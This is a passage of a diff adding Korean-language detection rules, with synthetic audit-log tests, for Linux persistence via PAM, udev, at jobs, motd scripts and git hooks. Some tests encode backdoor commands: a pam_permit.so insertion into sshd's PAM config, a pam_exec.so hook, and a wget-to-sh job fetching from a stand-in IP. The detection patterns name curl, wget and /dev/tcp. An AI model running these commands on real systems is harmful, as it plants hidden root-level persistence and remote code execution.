+  falsepositives: [관리자가 편집기로 OTP 등 인증 설정을 바꾸는 경우]
+  detection:
+    sel:
+      TargetFilename|startswith: [/etc/pam.d/, /etc/security/pam_]
+    filter:
+      Image|endswith: [/pam-auth-update, /authselect, /authconfig, /realm, /sssd, /dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf,
+        /pacman]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706350.050:8050): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=441 a3=1a4 items=2 ppid=1200 pid=8050 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706350.050:8050): cwd="/root"
+        type=PATH msg=audit(1764706350.050:8050): item=0 name="/etc/pam.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706350.050:8050): item=1 name="/etc/pam.d/sshd" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706350.050:8050):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706357.051:8051): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8051 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="sed" exe="/usr/bin/sed" key="watch"
+        type=CWD msg=audit(1764706357.051:8051): cwd="/root"
+        type=PATH msg=audit(1764706357.051:8051): item=0 name="/etc/pam.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706357.051:8051): item=1 name="/etc/pam.d/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706357.051:8051): item=2 name="/etc/pam.d/.tmp8051" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=PATH msg=audit(1764706357.051:8051): item=3 name="/etc/pam.d/common-auth" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706357.051:8051):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706364.052:8052): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8052 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="pam-auth-update" exe="/usr/sbin/pam-auth-update" key="watch"
+        type=CWD msg=audit(1764706364.052:8052): cwd="/root"
+        type=PATH msg=audit(1764706364.052:8052): item=0 name="/etc/pam.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706364.052:8052): item=1 name="/etc/pam.d/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706364.052:8052): item=2 name="/etc/pam.d/.tmp8052" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=PATH msg=audit(1764706364.052:8052): item=3 name="/etc/pam.d/common-auth" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706364.052:8052):
+- key: lnx-pam-module-write
+  title: PAM 인증 모듈(.so) 파일 생성·교체
+  description: 로그인 인증에 쓰이는 PAM 모듈 폴더의 .so 파일을 패키지 관리자가 아닌 프로그램이 썼다. pam_unix.so 를 바꿔치기해 모든 로그인을 가로채는 백도어 수법이다.
+  level: high
+  tags: [attack.persistence, attack.defense_evasion, attack.t1556.003]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|startswith: [/lib/x86_64-linux-gnu/security/, /usr/lib/x86_64-linux-gnu/security/, /lib64/security/, /usr/lib64/security/, /lib/security/, /usr/lib/security/, /lib/aarch64-linux-gnu/security/,
+        /usr/lib/aarch64-linux-gnu/security/]
+      TargetFilename|endswith: .so
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706371.053:8053): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8053 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="cp" exe="/usr/bin/cp" key="watch"
+        type=CWD msg=audit(1764706371.053:8053): cwd="/root"
+        type=PATH msg=audit(1764706371.053:8053): item=0 name="/usr/lib/x86_64-linux-gnu/security/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706371.053:8053): item=1 name="/usr/lib/x86_64-linux-gnu/security/pam_unix.so" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706371.053:8053):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706378.054:8054): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8054 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706378.054:8054): cwd="/root"
+        type=PATH msg=audit(1764706378.054:8054): item=0 name="/usr/lib/x86_64-linux-gnu/security/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706378.054:8054): item=1 name="/usr/lib/x86_64-linux-gnu/security/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706378.054:8054): item=2 name="/usr/lib/x86_64-linux-gnu/security/.tmp8054" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=PATH msg=audit(1764706378.054:8054): item=3 name="/usr/lib/x86_64-linux-gnu/security/pam_unix.so" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706378.054:8054):
+- key: lnx-pam-permit-or-exec-insert
+  title: PAM 설정에 pam_permit/pam_exec 줄을 명령으로 추가
+  description: echo·sed 로 /etc/pam.d 설정에 pam_permit.so(무조건 통과)나 pam_exec.so(로그인 때 프로그램 실행)를 넣었다. 비밀번호 확인을 무력화하거나 로그인 정보를 빼돌리는 백도어다.
+  level: high
+  tags: [attack.persistence, attack.t1556.003]
+  detection:
+    sel: {CommandLine|contains: /etc/pam.d/}
+    sel_m:
+      CommandLine|contains: [pam_permit.so, pam_exec.so]
+    sel_w:
+      CommandLine|contains: ['>>', '> /etc', sed -i, 'tee ']
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706385.055:8055): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8055 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706385.055:8055): argc=3 a0="sh" a1="-c" a2=6563686F2027617574682073756666696369656E742070616D5F7065726D69742E736F27203E3E202F6574632F70616D2E642F73736864
+        type=CWD msg=audit(1764706385.055:8055): cwd="/root"
+        type=PATH msg=audit(1764706385.055:8055): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706385.055:8055):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/sed -i 1iauth optional pam_exec.so quiet /var/tmp/.p /etc/pam.d/common-auth'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706392.056:8056): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8056 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="grep" exe="/usr/bin/grep" key="exec"
+        type=EXECVE msg=audit(1764706392.056:8056): argc=3 a0="grep" a1="pam_permit.so" a2="/etc/pam.d/common-auth"
+        type=CWD msg=audit(1764706392.056:8056): cwd="/root"
+        type=PATH msg=audit(1764706392.056:8056): item=0 name="/usr/bin/grep" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706392.056:8056):
+- key: lnx-udev-rule-write
+  title: 장치 이벤트 규칙(udev) 파일을 패키지 관리자 밖에서 생성
+  description: USB·디스크 같은 장치가 연결될 때 명령을 실행할 수 있는 udev 규칙 폴더에 패키지 관리자가 아닌 프로그램이 파일을 만들었다. 장치 이벤트를 이용한 숨은 지속 실행 수법이다.
+  level: medium
+  tags: [attack.persistence, attack.t1546.017]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [장치 이름 고정 등 관리자 설정 스크립트]
+  detection:
+    sel:
+      TargetFilename|startswith: [/etc/udev/rules.d/, /lib/udev/rules.d/, /usr/lib/udev/rules.d/, /run/udev/rules.d/]
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706399.057:8057): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8057 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706399.057:8057): cwd="/root"
+        type=PATH msg=audit(1764706399.057:8057): item=0 name="/etc/udev/rules.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706399.057:8057): item=1 name="/etc/udev/rules.d/99-net.rules" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706399.057:8057):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706406.058:8058): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8058 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706406.058:8058): cwd="/root"
+        type=PATH msg=audit(1764706406.058:8058): item=0 name="/lib/udev/rules.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706406.058:8058): item=1 name="/lib/udev/rules.d/60-persistent-storage.rules" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706406.058:8058):
+- key: lnx-udev-rule-run-suspicious
+  title: udev 규칙에 임시 폴더·다운로드 실행(RUN+=) 추가
+  description: udev 규칙의 RUN+= 항목에 임시 폴더 프로그램이나 셸 다운로드 명령을 넣었다. 장치가 바뀔 때마다 root 권한으로 악성 코드가 실행된다.
+  level: high
+  tags: [attack.persistence, attack.t1546.017]
+  detection:
+    sel: {CommandLine|contains: RUN+=}
+    sel_b:
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/, 'curl ', 'wget ', /bin/sh -c, /bin/bash -c]
+    condition: sel and sel_b
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706413.059:8059): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8059 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706413.059:8059): argc=3 a0="sh" a1="-c" a2=6563686F2027414354494F4E3D3D22616464222C2052554E2B3D222F7661722F746D702F2E752227203E202F6574632F756465762F72756C65732E642F37352D782E72756C6573
+        type=CWD msg=audit(1764706413.059:8059): cwd="/root"
+        type=PATH msg=audit(1764706413.059:8059): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706413.059:8059):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706420.060:8060): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8060 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706420.060:8060): argc=3 a0="sh" a1="-c" a2=6563686F2027414354494F4E3D3D22616464222C2052554E2B3D222F7573722F6C6F63616C2F62696E2F7573622D6261636B75702E73682227203E202F6574632F756465762F72756C65732E642F38302D7573622E72756C6573
+        type=CWD msg=audit(1764706420.060:8060): cwd="/root"
+        type=PATH msg=audit(1764706420.060:8060): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706420.060:8060):
+- key: lnx-at-job-download-or-tmp
+  title: at 예약 작업으로 다운로드·임시 폴더 프로그램 실행 예약
+  description: at 명령에 curl/wget 이나 임시 폴더 프로그램을 넘겨 나중에 실행되도록 예약했다. cron 보다 눈에 덜 띄는 일회성 예약 실행 수법이다.
+  level: high
+  tags: [attack.persistence, attack.execution, attack.t1053.002]
+  detection:
+    sel:
+      CommandLine|contains: ['| at ', '|at ', '| batch', '|batch']
+    sel_b:
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/, 'curl ', 'wget ', base64, /dev/tcp/]
+    condition: sel and sel_b
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706427.061:8061): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8061 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706427.061:8061): argc=3 a0="sh" a1="-c" a2=6563686F202777676574202D71202D4F2D20687474703A2F2F3230332E302E3131332E352F617C736827207C206174206E6F77202B2031206D696E757465
+        type=CWD msg=audit(1764706427.061:8061): cwd="/root"
+        type=PATH msg=audit(1764706427.061:8061): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706427.061:8061):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706434.062:8062): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8062 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706434.062:8062): argc=3 a0="sh" a1="-c" a2=6563686F202F7573722F6C6F63616C2F62696E2F7265706F72742E7368207C2061742032333A3030
+        type=CWD msg=audit(1764706434.062:8062): cwd="/root"
+        type=PATH msg=audit(1764706434.062:8062): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706434.062:8062):
+- key: lnx-at-spool-write-unusual
+  title: at 작업 폴더에 at 명령이 아닌 프로그램이 파일을 씀
+  description: at 예약 작업 파일이 보관되는 폴더에 at/atd 가 아닌 프로그램이 파일을 만들었다. 예약 작업을 직접 심어 기록을 피하려는 시도일 수 있다.
+  level: medium
+  tags: [attack.persistence, attack.t1053.002]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|startswith: [/var/spool/cron/atjobs/, /var/spool/at/]
+    filter:
+      Image|endswith: [/at, /atd, /batch]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706441.063:8063): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8063 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="watch"
+        type=CWD msg=audit(1764706441.063:8063): cwd="/root"
+        type=PATH msg=audit(1764706441.063:8063): item=0 name="/var/spool/cron/atjobs/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706441.063:8063): item=1 name="/var/spool/cron/atjobs/a0001b01a2b3c4" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706441.063:8063):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706448.064:8064): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8064 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="at" exe="/usr/bin/at" key="watch"
+        type=CWD msg=audit(1764706448.064:8064): cwd="/root"
+        type=PATH msg=audit(1764706448.064:8064): item=0 name="/var/spool/cron/atjobs/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706448.064:8064): item=1 name="/var/spool/cron/atjobs/a0001a01a2b3c4" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706448.064:8064):
+- key: lnx-motd-script-write
+  title: 로그인 안내문(motd) 스크립트를 패키지 관리자 밖에서 생성
+  description: SSH 로그인 때 root 권한으로 실행되는 /etc/update-motd.d 스크립트를 패키지 관리자가 아닌 프로그램이 만들었다. 관리자가 로그인할 때마다 백도어가 실행된다.
+  level: medium
+  tags: [attack.persistence, attack.t1037]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [회사 안내문을 넣는 관리 스크립트]
+  detection:
+    sel: {TargetFilename|startswith: /etc/update-motd.d/}
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706455.065:8065): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8065 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706455.065:8065): cwd="/root"
+        type=PATH msg=audit(1764706455.065:8065): item=0 name="/etc/update-motd.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706455.065:8065): item=1 name="/etc/update-motd.d/30-sysinfo" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706455.065:8065):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706462.066:8066): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8066 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706462.066:8066): cwd="/root"
+        type=PATH msg=audit(1764706462.066:8066): item=0 name="/etc/update-motd.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706462.066:8066): item=1 name="/etc/update-motd.d/50-landscape-sysinfo" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706462.066:8066):
+- key: lnx-git-hook-write
+  title: git 저장소 훅(hooks) 스크립트 생성
+  description: 서버의 git 저장소 .git/hooks 아래에 실행 스크립트가 생겼다. git pull·commit 때 자동 실행되므로 배포 서버에 몰래 지속 실행을 심는 데 쓰인다.
+  level: medium
+  tags: [attack.persistence, attack.t1546]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [개발 서버에서 pre-commit 같은 훅 관리 도구 사용]
+  detection:
+    sel: {TargetFilename|contains: /.git/hooks/}
+    filter: {TargetFilename|endswith: .sample}
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706469.067:8067): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8067 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706469.067:8067): cwd="/root"
+        type=PATH msg=audit(1764706469.067:8067): item=0 name="/var/www/html/.git/hooks/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706469.067:8067): item=1 name="/var/www/html/.git/hooks/post-merge" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706469.067:8067):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706476.068:8068): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8068 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="php8.1" exe="/usr/bin/php8.1" key="watch"
+        type=CWD msg=audit(1764706476.068:8068): cwd="/var/www/html"
+        type=PATH msg=audit(1764706476.068:8068): item=0 name="/srv/app/.git/hooks/" inode=300 dev=08:01 mode=040755 ouid=33 ogid=33 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706476.068:8068): item=1 name="/srv/app/.git/hooks/pre-commit" inode=301 dev=08:01 mode=0100644 ouid=33 ogid=33 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706476.068:8068):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706483.069:8069): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8069 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="git" exe="/usr/bin/git" key="watch"
+        type=CWD msg=audit(1764706483.069:8069): cwd="/root"
+        type=PATH msg=audit(1764706483.069:8069): item=0 name="/srv/app/.git/hooks/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706483.069:8069): item=1 name="/srv/app/.git/hooks/pre-push.sample" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706483.069:8069):
+- key: lnx-git-hookspath-tmp
+  title: git 훅 경로를 임시 폴더로 변경
+  description: git config core.hooksPath 를 /tmp 같은 임시 폴더로 바꿨다. git 명령을 쓸 때마다 그 폴더의 스크립트가 실행되게 하는 수법이다.
+  level: high
+  tags: [attack.persistence, attack.t1546]
+  detection:
+    sel: {Image|endswith: /git, CommandLine|contains: core.hooksPath}
+    sel_t:
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/]
+    condition: sel and sel_t
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706490.070:8070): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8070 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="git" exe="/usr/bin/git" key="exec"
+        type=EXECVE msg=audit(1764706490.070:8070): argc=5 a0="git" a1="config" a2="--global" a3="core.hooksPath" a4="/dev/shm/.h"
+        type=CWD msg=audit(1764706490.070:8070): cwd="/root"
+        type=PATH msg=audit(1764706490.070:8070): item=0 name="/usr/bin/git" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706490.070:8070):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706497.071:8071): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8071 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="git" exe="/usr/bin/git" key="exec"
+        type=EXECVE msg=audit(1764706497.071:8071): argc=4 a0="git" a1="config" a2="core.hooksPath" a3=".githooks"
+        type=CWD msg=audit(1764706497.071:8071): cwd="/srv/app"
+        type=PATH msg=audit(1764706497.071:8071): item=0 name="/usr/bin/git" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706497.071:8071):
+- key: lnx-git-fsmonitor-command
+  title: git fsmonitor 에 외부 명령 지정
+  description: git config core.fsmonitor 에 true/false 가 아닌 명령을 지정했다. git status 처럼 평범한 명령을 실행할 때마다 그 명령이 몰래 실행된다.
+  level: medium
+  tags: [attack.persistence, attack.execution, attack.t1546]
+  detection:
+    sel: {Image|endswith: /git, CommandLine|contains: core.fsmonitor}
+    filter:
+      CommandLine|endswith: [' true', ' false', --unset core.fsmonitor, ' core.fsmonitor']
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706504.072:8072): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8072 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="git" exe="/usr/bin/git" key="exec"
+        type=EXECVE msg=audit(1764706504.072:8072): argc=4 a0="git" a1="config" a2="core.fsmonitor" a3="/tmp/.m"
+        type=CWD msg=audit(1764706504.072:8072): cwd="/srv/app"
+        type=PATH msg=audit(1764706504.072:8072): item=0 name="/usr/bin/git" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706504.072:8072):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706511.073:8073): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8073 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="git" exe="/usr/bin/git" key="exec"
+        type=EXECVE msg=audit(1764706511.073:8073): argc=4 a0="git" a1="config" a2="core.fsmonitor" a3="true"
+        type=CWD msg=audit(1764706511.073:8073): cwd="/srv/app"
+        type=PATH msg=audit(1764706511.073:8073): item=0 name="/usr/bin/git" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706511.073:8073):
+- key: lnx-authorized-keys-write-by-web-account
+  title: 웹 서버 계정이 SSH 접속 허용 키(authorized_keys)를 씀
